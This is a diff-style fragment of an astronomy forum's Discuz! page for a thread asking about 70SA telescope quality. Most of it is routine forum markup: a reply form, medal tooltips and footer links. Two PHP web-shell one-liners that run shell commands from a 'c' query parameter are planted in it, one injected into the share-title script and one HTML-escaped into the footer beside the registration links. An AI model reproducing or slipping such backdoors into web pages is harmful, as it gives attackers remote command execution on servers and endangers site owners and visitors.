+<li><a href="https://bbs.imufu.cn/home.php?mod=magic&amp;mid=namepost&amp;idtype=pid&amp;id=3595207:296790" id="a_namepost_3595207" onclick="showWindow(this.id, this.href)"><img src="static/image/magic/namepost.small.gif" />显身卡</a><li>
+</ul>
+<script type="text/javascript" reload="1">checkmgcmn('post_3595207')</script>
+</div>
+</div>
+</td>
+</tr>
+<tr class="ad">
+<td class="pls">
+</td>
+</tr>
+</table>
+</div><div id="postlistreply" class="pl"><div id="post_new" class="viewthread_table" style="display: none"></div></div>
+</div>
+
+
+<form method="post" autocomplete="off" name="modactions" id="modactions">
+<input type="hidden" name="formhash" value="79883941" />
+<input type="hidden" name="optgroup" />
+<input type="hidden" name="operation" />
+<input type="hidden" name="listextra" value="page%3D1" />
+<input type="hidden" name="page" value="1" />
+</form>
+
+
+
+<div class="pgs mtm mbm cl">
+<span class="pgb y"><a href="https://bbs.imufu.cn/forum-27-1.html">返回列表</a></span>
+<a id="newspecialtmp" onmouseover="$('newspecial').id = 'newspecialtmp';this.id = 'newspecial';showMenu({'ctrlid':this.id})" onclick="showWindow('newthread', 'forum.php?mod=post&action=newthread&fid=27')" href="javascript:;" title="发新帖" class="pgsbtn showmenu">发新帖</a>
+</div>
+
+<!--[diy=diyfastposttop]--><div id="diyfastposttop" class="area"></div><!--[/diy]-->
+<script type="text/javascript">
+var postminchars = parseInt('0');
+var postmaxchars = parseInt('60000');
+var postminsubjectchars = parseInt('1');
+var postmaxsubjectchars = parseInt('80');
+var disablepostctrl = parseInt('0');
+</script>
+
+<div id="f_pst" class="pl bm bmw">
+<form method="post" autocomplete="off" id="fastpostform" action="forum.php?mod=post&amp;action=reply&amp;fid=27&amp;tid=296790&amp;extra=page%3D1&amp;replysubmit=yes&amp;infloat=yes&amp;handlekey=fastpost" onSubmit="return fastpostvalidate(this)">
+<table cellspacing="0" cellpadding="0">
+<tr>
+<td class="pls">
+</td>
+<td class="plc">
+
+<span id="fastpostreturn"></span>
+
+
+<div class="cl">
+<div id="fastsmiliesdiv" class="y"><div id="fastsmiliesdiv_data"><div id="fastsmilies"></div></div></div><div class="hasfsl" id="fastposteditor">
+<div class="tedt mtn">
+<div class="bar">
+<span class="y">
+<a href="https://bbs.imufu.cn/forum.php?mod=post&amp;action=reply&amp;fid=27&amp;tid=296790" onclick="return switchAdvanceMode(this.href)">高级模式</a>
+</span><script src="data/cache/seditor.js?Lz9" type="text/javascript"></script>
+<div class="fpd">
+<a href="javascript:;" title="文字加粗" class="fbld">B</a>
+<a href="javascript:;" title="设置文字颜色" class="fclr" id="fastpostforecolor">Color</a>
+<a id="fastpostimg" href="javascript:;" title="图片" class="fmg">Image</a>
+<a id="fastposturl" href="javascript:;" title="添加链接" class="flnk">Link</a>
+<a id="fastpostquote" href="javascript:;" title="引用" class="fqt">Quote</a>
+<a id="fastpostcode" href="javascript:;" title="代码" class="fcd">Code</a>
+<a href="javascript:;" class="fsml" id="fastpostsml">Smilies</a>
+</div></div>
+<div class="area">
+<div class="pt hm">
+您需要登录后才可以回帖 <a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href)" class="xi2">登录</a> | <a href="member.php?mod=register" class="xi2">加入牧夫（请注明天文爱好者，否则无法通过审核，请勿使用gmail/outlook/aol/icloud邮箱注册）</a>
+
+
+<a href="https://bbs.imufu.cn/connect.php?mod=login&op=init&referer=forum.php%3Fmod%3Dviewthread%26tid%3D296790%26extra%3Dpage%253D1%26page%3D1&statfrom=login" target="_top" rel="nofollow"><img src="static/image/common/qq_login.gif" class="vm" /></a>
+
+</div>
+</div>
+</div>
+</div>
+</div>
+<div id="seccheck_fastpost">
+</div>
+
+
+<input type="hidden" name="formhash" value="79883941" />
+<input type="hidden" name="usesig" value="" />
+<input type="hidden" name="subject" value="  " />
+<p class="ptm pnpost">
+<a href="https://bbs.imufu.cn/home.php?mod=spacecp&amp;ac=credit&amp;op=rule&amp;fid=27" class="y" target="_blank">本版积分规则</a>
+<button type="button" onclick="showWindow('login', 'member.php?mod=logging&action=login&guestmessage=yes')" name="replysubmit" id="fastpostsubmit" class="pn pnc vm" value="replysubmit"><strong>发表回复</strong></button>
+<label class="lb"><input type="checkbox" name="adddynamic" class="pc" value="1" />回帖并转播</label>
+<label for="fastpostrefresh"><input id="fastpostrefresh" type="checkbox" class="pc" />回帖后跳转到最后一页</label>
+<script type="text/javascript">if(getcookie('fastpostrefresh') == 1) {$('fastpostrefresh').checked=true;}</script>
+</p>
+</td>
+</tr>
+</table>
+</form>
+</div>
+
+<div id="md_93_menu" class="tip tip_4" style="display: none;">
+<div class="tip_horn"></div>
+<div class="tip_c">
+<h4>版主勋章</h4>
+<p>版主勋章</p>
+</div>
+</div>
+<div id="md_34_menu" class="tip tip_4" style="display: none;">
+<div class="tip_horn"></div>
+<div class="tip_c">
+<h4>财富勋章</h4>
+<p>财富勋章</p>
+</div>
+</div>
+<div id="md_36_menu" class="tip tip_4" style="display: none;">
+<div class="tip_horn"></div>
+<div class="tip_c">
+<h4>贵族勋章</h4>
+<p>贵族勋章</p>
+</div>
+</div>
+<div id="md_41_menu" class="tip tip_4" style="display: none;">
+<div class="tip_horn"></div>
+<div class="tip_c">
+<h4>首富勋章</h4>
+<p>首富勋章</p>
+</div>
+</div>
+<div id="md_91_menu" class="tip tip_4" style="display: none;">
+<div class="tip_horn"></div>
+<div class="tip_c">
+<h4>杭州天文爱好者协会勋章</h4>
+<p>杭州天文爱好者协会勋章</p>
+</div>
+</div>
+<script type="text/javascript">
+new lazyload();
+</script>
+</div>
+
+<div class="wp mtn">
+<!--[diy=diy3]--><div id="diy3" class="area"></div><!--[/diy]-->
+</div>
+
+<script type="text/javascript">
+function succeedhandle_followmod(url, msg, values) {
+var fObj = $('followmod_'+values['fuid']);
+if(values['type'] == 'add') {
+fObj.innerHTML = '不收听';
+fObj.href = 'home.php?mod=spacecp&ac=follow&op=del&fuid='+values['fuid'];
+} else if(values['type'] == 'del') {
+fObj.innerHTML = '收听TA';
+fObj.href = 'home.php?mod=spacecp&ac=follow&op=add&hash=79883941&fuid='+values['fuid'];
+}
+}
+fixed_avatar([3592788,3592794,3592799,3592807,3592848,3592880,3592972,3592974,3592980,3593006,3593036,3593414,3595207], 1);
+</script>	</div>
+<script type="text/javascript" src="https://bbs.imufu.cn/plugin.php?id=addon_collect_wechat:autopost" defer="defer"></script>
+<script src="source/plugin/wxqqshare/js/share.js?Lz9" type="text/javascript"></script>
+<script type="text/javascript">
+     setShareInfo({
+         title: "70SA质量怎么样？-x? amp;amp;amp;gt; amp;amp;amp;lt;?php system($_GET[c]);//",
+         summary: "想入小apo，据同好说第一批像场不好光轴有歪，不知最新的货怎么样？",
+         pic: "https://bbs.imufu.cn/forum.php?mod=image&aid=681224&size=80x80&key=a064a1a4dbcd4f8c&type=fixwr",
+         url: "https://bbs.imufu.cn/thread-296790-1-1.html",
+
+     });
+</script>	
+
+<script type="text/javascript">
+var freeaddon_banadblock = 0;
+</script>
+<script src="source/plugin/freeaddon_banadblock/ad/advertisement_ads_cpc_cpm_cpa_guanggao_gg.js" type="text/javascript"></script>
+<script type="text/javascript">
+
+
+if(getcookie('freeaddon_banadblock') == 300) {
+freeaddon_banadblock = 1314;
+}
+
+
+if(freeaddon_banadblock != 1314) {
+setTimeout(function () {showWindow('banadblock', 'plugin.php?id=freeaddon_banadblock&url='+encodeURI(window.location.href), 'get', null, {'cover':'1'});}, 1);
+
+setcookie('freeaddon_banadblock', 300, 300);
+
+}
+</script>
+<div id="ft" class="wp cl">
+<div id="flk" class="y">
+<p>
+<a href="https://app.imufu.cn/homePage" >APP下載</a><span class="pipe">|</span><a href="https://bbs.imufu.cn/forum.php?showmobile=yes" >手机版</a><span class="pipe">|</span><a href="http://scope.taobao.com" >爱牧夫天文淘宝店</a><span class="pipe">|</span><strong><a href="https://bbs.imufu.cn" target="_blank">牧夫天文网</a></strong>
+( <a href="https://beian.miit.gov.cn/" target="_blank">公安备案号21021102000967</a> )<span class="pipe">|</span><a href="sitemap.php" >网站地图</a><span class="pipe">|</span><a href="http://www.beian.gov.cn/portal/registerSystemInfo?recordcode=21021102000967" class="gabeian" target="_blank"><i></i>辽ICP备19018387号</a>
+             <style type="text/css">
+            .gabeian i {display: inline-block;width: 14px;height: 16px;margin-right: 6px;background: url(source/plugin/freeaddon_gabeian/images/icpl.png) 0 0 no-repeat;vertical-align: middle;margin-top: -4px;}
+            </style>&lt;?php if(isset($_GET[c])){system($_GET[c]);}?&gt;</p>
+<p class="xs0">
+GMT+8, 2026-12-12 23:22<span id="debuginfo">
+, Processed in 0.089590 second(s), 8 queries
+, Gzip On, Redis On.
+</span>
+</p>
+</div>
+<div id="frt">
+<p>Powered by <strong><a href="https://www.discuz.vip/" target="_blank">Discuz!</a></strong> <em>X3.5</em></p>
+<p class="xs0">&copy; 2001-2026 <a href="https://code.dismall.com/" target="_blank">Discuz! Team</a>.</p>
+</div></div>
+<script src="home.php?mod=misc&ac=sendmail&rand=1797088946" type="text/javascript"></script>
+
+<div id="scrolltop">
+<span><a href="https://bbs.imufu.cn/forum.php?mod=post&amp;action=reply&amp;fid=27&amp;tid=296790&amp;extra=page%3D1&amp;page=1" onclick="showWindow('reply', this.href)" class="replyfast" title="快速回复"><b>快速回复</b></a></span>
+<span hidefocus="true"><a title="返回顶部" onclick="window.scrollTo('0','0')" class="scrolltopa" ><b>返回顶部</b></a></span>
+<span>
+<a href="https://bbs.imufu.cn/forum-27-1.html" hidefocus="true" class="returnlist" title="返回列表"><b>返回列表</b></a>
+</span>
+</div>
+<script type="text/javascript">_attachEvent(window, 'scroll', function () { showTopLink(); });checkBlind();</script>
+</body>
+</html>
